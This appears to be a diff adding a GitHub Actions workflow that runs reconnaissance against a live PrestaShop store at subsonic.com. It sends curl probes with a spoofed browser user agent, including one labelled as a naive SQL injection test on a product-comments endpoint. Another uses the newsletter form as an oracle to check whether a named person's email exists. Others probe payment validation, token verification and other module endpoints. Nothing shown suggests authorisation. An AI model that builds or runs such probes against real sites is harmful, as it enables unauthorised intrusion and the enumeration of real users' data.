@@ -1,0 +1,37 @@
+name: i14688live2
+on:
+  workflow_dispatch:
+    inputs:
+      k:
+        description: k
+        required: false
+        default: w
+jobs:
+  live:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: run
+        run: |
+          echo START
+          B=https://subsonic.com
+          UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'
+          echo "=== A productcomments CommentGrade (SQLi naive) ==="
+          curl -sk --max-time 30 -A "$UA" -w '\nHTTP=%{http_code} LEN=%{size_download}\n' "$B/fr/module/productcomments/CommentGrade?id_products[]=880&id_products[]=1"
+          echo "=== B productcomments ListComments ==="
+          curl -sk --max-time 30 -A "$UA" -w '\nHTTP=%{http_code} LEN=%{size_download}\n' "$B/fr/module/productcomments/ListComments?id_product=880&page=1"
+          echo "=== C newsletter oracle epernelle@subsonic.fr (existing likely) ==="
+          curl -sk --max-time 30 -A "$UA" -X POST -H 'Content-Type: application/x-www-form-urlencoded' --data "email=epernelle@subsonic.fr&action=0&submitNewsletter=1&blockHookName=displayFooter" -w '\nHTTP=%{http_code}\n' "$B/fr/module/ps_emailsubscription/subscription"
+          echo "=== D productcomments ReportComment anon ==="
+          curl -sk --max-time 30 -A "$UA" -w '\nHTTP=%{http_code}\n' "$B/fr/module/productcomments/ReportComment?id_product_comment=1"
+          echo "=== E ps_wirepayment validation ==="
+          curl -sk --max-time 30 -A "$UA" -w '\nHTTP=%{http_code} LEN=%{size_download}\n' "$B/fr/module/ps_wirepayment/validation"
+          echo "=== F ps_emailsubscription verification bad token ==="
+          curl -sk --max-time 30 -A "$UA" -w '\nHTTP=%{http_code}\n' "$B/fr/module/ps_emailsubscription/verification?token=aaaa"
+          echo "=== G contactform index ==="
+          curl -sk --max-time 30 -A "$UA" -w '\nHTTP=%{http_code} LEN=%{size_download}\n' "$B/fr/module/contactform/contactform"
+          echo "=== H ps_shoppingcart ajax ==="
+          curl -sk --max-time 30 -A "$UA" -w '\nHTTP=%{http_code}\n' "$B/fr/module/ps_shoppingcart/ajax"
+          echo "=== I ps_emailalerts account ==="
+          curl -sk --max-time 30 -A "$UA" -w '\nHTTP=%{http_code} LEN=%{size_download}\n' "$B/fr/module/ps_emailalerts/account"
+          echo DONE
